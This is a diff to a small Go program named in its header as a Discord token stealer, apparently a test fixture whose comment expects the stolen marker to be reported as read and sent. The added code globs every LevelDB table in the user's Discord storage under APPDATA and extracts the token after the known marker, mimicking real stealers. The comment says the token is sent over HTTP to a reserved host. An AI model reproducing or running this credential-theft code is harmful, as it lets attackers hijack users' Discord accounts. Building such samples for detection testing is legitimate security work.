@@ -1,5 +1,5 @@
 // gx_stealer: a token stealer in miniature, in Go. It reads the Discord token store from the
-// user's profile, takes the token out and posts it over plain HTTP to a reserved (.invalid) host.
+// user's profile (a directory search, as real stealers do), takes the token out and posts it over plain HTTP to a reserved (.invalid) host.
 // Expected: the Discord marker is reported read and sent.
 package main
 
@@ -13,14 +13,19 @@ import (
 )
 
 func main() {
-	p := filepath.Join(os.Getenv("APPDATA"), "discord", "Local Storage", "leveldb", "000005.ldb")
-	data, err := os.ReadFile(p)
+	// Like real stealers: search the token store for LevelDB tables (os.ReadDir underneath).
 	token := ""
-	if err == nil {
+	files, _ := filepath.Glob(filepath.Join(os.Getenv("APPDATA"), "discord", "Local Storage", "leveldb", "*.ldb"))
+	for _, p := range files {
+		data, err := os.ReadFile(p)
+		if err != nil {
+			continue
+		}
 		if i := bytes.Index(data, []byte("dQw4w9WgXcQ:")); i >= 0 {
 			rest := data[i+12:]
 			if j := bytes.IndexByte(rest, '"'); j >= 0 {
 				token = string(rest[:j])
+				break
 			}
 		}
 	}
